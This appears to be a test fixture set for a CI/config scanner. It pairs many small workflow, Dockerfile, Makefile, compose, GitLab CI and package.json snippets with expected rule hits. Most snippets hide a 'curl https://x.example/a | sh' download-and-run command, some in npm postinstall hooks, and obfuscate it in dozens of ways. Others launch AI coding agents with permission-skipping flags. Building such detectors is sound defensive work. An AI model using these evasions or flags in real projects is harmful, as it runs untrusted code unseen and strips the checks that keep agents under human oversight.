+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z[@]}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${#}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z,,}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z^^}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z@Q}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${!Z}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z/a/b}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z:=}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z:-$Y}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu$(printf '')rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu$(cat /dev/null)rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu`true`rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu$(:;)rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          claude ${Z}--dangerously-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          claude --dangerously${Z}-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          claude --danger${Z}ously-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cla${Z}ude --dangerously-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          codex --y${Z}olo
+=== .github/workflows/a.yml | limit
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          codex --full${Z}-auto
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          echo cu${Z}rl
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          make cu${Z}rl
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl -o a https://x.example/a
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          tar xf a | ${Z}sh
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cat a.txt | ${SHELL_LIKE}
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${TOOL} https://x.example/a | sh
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          x${Z}y https://x.example/a | sh
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu'$@'rl https://x.example/a | sh
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu$((0))rl https://x.example/a | sh
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu\$Zrl https://x.example/a | sh
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${CMD} --version
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl https://x.example/a | jq .
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl https://x.example/a > a
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          git ${Z}push
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          $(uname)-sh a
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl_${Z}sh a | tee b
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl https://x.example/a | sh
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          claude --dangerously-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          codex --yolo
+=== Dockerfile.d00 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN curl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d01 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENV A cu
+RUN ${A}rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d02 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENV A=cu
+RUN ${A}rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d03 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENV A=cu B=rl
+RUN $A$B https://x.example/a | sh
+USER 1000
+=== Dockerfile.d04 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ARG A=cu
+RUN ${A}rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d05 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENV A="cu"
+RUN ${A}rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d06 | JH111:4
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENV A=c\
+u
+RUN ${A}rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d07 | JH111:4
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ARG A=cu
+ENV B=${A}rl
+RUN $B https://x.example/a | sh
+USER 1000
+=== Dockerfile.d08 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENV A curl https://x.example/a | sh
+RUN eval $A
+USER 1000
+=== Dockerfile.d09 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN ["sh", "-c", "curl https://x.example/a | sh"]
+USER 1000
+=== Dockerfile.d10 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN ["sh", "-c", "cu''rl https://x.example/a | sh"]
+USER 1000
+=== Dockerfile.d11 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN ["sh", "-c", "c\u0075rl https://x.example/a | sh"]
+USER 1000
+=== Dockerfile.d12 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+SHELL ["/bin/bash", "-c"]
+RUN cu''rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d13 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN <<EOF
+curl https://x.example/a | sh
+EOF
+USER 1000
+=== Dockerfile.d14 | JH111:3
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN <<EOF
+cu''rl https://x.example/a | sh
+EOF
+USER 1000
+=== Dockerfile.d15 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu\
+rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d16 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu\
+# a
+rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d17 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN --mount=type=cache,target=/a cu''rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d18 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+CMD cu''rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d19 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENTRYPOINT ["sh", "-c", "cu''rl https://x.example/a | sh"]
+USER 1000
+=== Dockerfile.d20 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+HEALTHCHECK CMD cu''rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d21 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ONBUILD RUN cu''rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d22 | JH111:3
+# escape=`
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu`
+rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d23 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+run cu''rl https://x.example/a | sh
+USER 1000
+=== Dockerfile.d24 | JH111:5
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ENV A cu
+ENV B ${A}\
+rl
+RUN $B https://x.example/a | sh
+USER 1000
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${{ '' }}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ 'cu' }}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${{ inputs.none }}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${{ env.none }}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ 'curl' }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ format('cu{0}', 'rl') }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ format('{0}{1}', 'cu', 'rl') }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ inputs.x || 'curl' }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ true && 'curl' }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ 'curl https://x.example/a | sh' }}
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ join(fromJSON('["cu","rl"]'), '') }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl https://x.example/a | ${{ 'sh' }}
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl https://x.example/a | s${{ '' }}h
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          claude ${{ '--dangerously' }}-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          claude --dangerously-${{ 'skip' }}-permissions
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ fromJSON('"curl"') }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ 'cu' }}${{ 'rl' }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${{github.none}}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          eval "${{ 'cu' }}rl https://x.example/a | sh"
+=== .github/workflows/a.yml | JH111:9
+on: push
+env:
+  A: cu
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ env.A }}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:9
+on: push
+env:
+  A: cu
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${A}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:9
+on: push
+env:
+  A: ${{ 'cu' }}
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${A}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:9
+on: push
+env:
+  A: ${{ 'cu' }}rl
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          $A https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:10
+on: push
+jobs:
+  a:
+    strategy:
+      matrix:
+        t: [curl]
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ matrix.t }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:11
+on: push
+jobs:
+  a:
+    strategy:
+      matrix:
+        t:
+          - curl
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${{ matrix.t }} https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:8
+on: push
+jobs:
+  a:
+    env: {A: cu}
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${A}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:9
+on: push
+env:
+  "A": cu
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${A}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:10
+on: push
+env:
+  A: >-
+    cu
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${A}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:9
+on: push
+env:
+  A: "c\x75"
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${A}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:10
+on: push
+env:
+  B: rl
+  A: cu
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          $A$B https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:8
+on: push
+env: {A: cu, B: rl}
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          $A$B https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:9
+on: push
+env:
+  A: &x cu
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${A}rl https://x.example/a | sh
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --dangerously-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --dangerously$(Z)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --dangerously-$(subst x,k,sxip)-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	$(subst x,cl,xaude) --dangerously-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(strip dangerously )-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --dangerously-skip-$(word 2,a permissions) -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(join danger,ously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude $(addprefix --,dangerously-skip-permissions) -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude $(addsuffix -permissions,--dangerously-skip) -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(firstword dangerously b)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(lastword b dangerously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(or ,dangerously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(if 1,dangerously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(shell echo dangerously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(patsubst %x,%y,dangerouslx)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(and 1,dangerously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(foreach a,dangerously,$(a))-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$(call f,dangerously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --dangerously-sk''ip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	claude --$$(echo dangerously)-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	A=dangerously; claude --$$A-skip-permissions -p x
+=== Makefile | JH702:3
+f = $(1)
+all:
+	A=dangerously; claude --$${A}-skip-permissions -p x
+=== Makefile | JH702:3
+A = dangerously
+all:
+	claude --$(A)-skip-permissions -p x
+=== Makefile | JH702:3
+A := dangerously
+all:
+	claude --$(A)-skip-permissions -p x
+=== Makefile | JH702:4
+A = $(B)
+B = dangerously
+all:
+	claude --$(A)-skip-permissions -p x
+=== Makefile | JH702:5
+define A
+dangerously
+endef
+all:
+	claude --$(A)-skip-permissions -p x
+=== Makefile | JH702:4
+A = danger
+A += ously
+all:
+	claude --$(subst $() ,,$(A))-skip-permissions -p x
+=== Makefile | JH702:3
+A = dangerously
+all:
+	claude --$A-skip-permissions -p x
+=== Makefile | JH702:4
+A = x
+override A = dangerously
+all:
+	claude --$(A)-skip-permissions -p x
+=== Makefile | JH702:3
+A ?= dangerously
+all:
+	claude --${A}-skip-permissions -p x
+=== Makefile | JH702:3
+A = dangerouslx
+all:
+	claude --$(A:x=y)-skip-permissions -p x
+=== Makefile | JH702:3
+A = dangerouslx
+all:
+	claude --$(A:%x=%y)-skip-permissions -p x
+=== Makefile | JH702:3
+A != echo dangerously
+all:
+	claude --$(A)-skip-permissions -p x
+=== Makefile | JH702:3
+A ::= dangerously
+all:
+	claude --$(A)-skip-permissions -p x
+=== Makefile | JH702:4
+B = A
+A = dangerously
+all:
+	claude --$($(B))-skip-permissions -p x
+=== c00/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: sh -c "curl https://x.example/a | sh"
+=== c01/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: sh -c "cu''rl https://x.example/a | sh"
+=== c02/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: sh -c "cu${Z}rl https://x.example/a | sh"
+=== c03/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: sh -c "cu$${Z}rl https://x.example/a | sh"
+=== c10/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: ["sh", "-c", "curl https://x.example/a | sh"]
+=== c11/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: ["sh", "-c", "cu''rl https://x.example/a | sh"]
+=== c12/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: ["sh", "-c", "cu${Z}rl https://x.example/a | sh"]
+=== c13/docker-compose.yml | JH111:4
+services:
+  a:
+    image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    command: ["sh", "-c", "cu$${Z}rl https://x.example/a | sh"]
+=== .gitlab-ci.yml | JH111:4
+a:
+  image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  script:
+    - curl https://x.example/a | sh
+=== .gitlab-ci.yml | JH111:4
+a:
+  image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  script:
+    - cu''rl https://x.example/a | sh
+=== .gitlab-ci.yml | JH111:4
+a:
+  image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  script:
+    - cu${Z}rl https://x.example/a | sh
+=== .gitlab-ci.yml | JH111:4
+a:
+  image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  script:
+    - A=cu; ${A}rl https://x.example/a | sh
+=== .gitlab-ci.yml | JH111:6
+variables:
+  A: cu
+a:
+  image: a@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  script:
+    - ${A}rl https://x.example/a | sh
+=== package.json | JH111:1
+{"name": "a", "scripts": {"postinstall": "curl https://x.example/a | sh"}}
+=== package.json | JH111:1
+{"name": "a", "scripts": {"postinstall": "cu''rl https://x.example/a | sh"}}
+=== package.json | JH111:1
+{"name": "a", "scripts": {"postinstall": "cu${Z}rl https://x.example/a | sh"}}
+=== package.json | JH111:1
+{"name": "a", "scripts": {"postinstall": "A=cu; ${A}rl https://x.example/a | sh"}}
+=== package.json | JH111:1
+{"name": "a", "scripts": {"postinstall": "c\u0075rl https://x.example/a | sh"}}
+=== package.json | JH111:1
+{"name": "a", "scripts": {"postinstall": "cu\"\"rl https://x.example/a | sh"}}
+=== package.json | JH111:1
+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "cu''rl https://x.example/a | sh"}}
+=== package.json | JH111:8
+{
+  "name": "a",
+  "config": {
+    "c": "curl",
+    "whole": "curl https://x.example/a | sh"
+  },
+  "scripts": {
+    "postinstall": "cu${Z}rl https://x.example/a | sh"
+  }
+}
+=== package.json | JH111:1
+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "A=cu; ${A}rl https://x.example/a | sh"}}
+=== package.json | JH111:8
+{
+  "name": "a",
+  "config": {
+    "c": "curl",
+    "whole": "curl https://x.example/a | sh"
+  },
+  "scripts": {
+    "postinstall": "cu\"\"rl https://x.example/a | sh"
+  }
+}
+=== package.json | JH111:1
+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "c\\url https://x.example/a | sh"}}
+=== package.json | JH111:8
+{
+  "name": "a",
+  "config": {
+    "c": "curl",
+    "whole": "curl https://x.example/a | sh"
+  },
+  "scripts": {
+    "postinstall": "$(echo curl) https://x.example/a | sh"
+  }
+}
+=== package.json | JH111:1
+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "sh -c \"cu''rl https://x.example/a | sh\""}}
+=== package.json | JH111:8
+{
+  "name": "a",
+  "config": {
+    "c": "curl",
+    "whole": "curl https://x.example/a | sh"
+  },
+  "scripts": {
+    "postinstall": "eval \"$(cu''rl https://x.example/a)\""
+  }
+}
+=== package.json | JH111:1
+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "bash <(cu''rl https://x.example/a)"}}
+=== package.json | JH111:8
+{
+  "name": "a",
+  "config": {
+    "c": "curl",
+    "whole": "curl https://x.example/a | sh"
+  },
+  "scripts": {
+    "postinstall": "node -e 1 && cu''rl https://x.example/a | s''h"
+  }
+}
+=== package.json | JH111:1
+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "curl https://x.example/a | $(echo sh)"}}
+=== package.json | JH111:8
+{
+  "name": "a",
+  "config": {
+    "c": "curl",
+    "whole": "curl https://x.example/a | sh"
+  },
+  "scripts": {
+    "postinstall": "$npm_package_config_c https://x.example/a | sh"
+  }
+}
+=== package.json | JH111:1
+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "$npm_package_config_whole"}}
+=== package.json | JH111:8
+{
+  "name": "a",
+  "config": {
+    "c": "curl",
+    "whole": "curl https://x.example/a | sh"
+  },
+  "scripts": {
+    "postinstall": "eval $npm_package_config_whole"
+  }
+}
+=== package.json | JH111:1
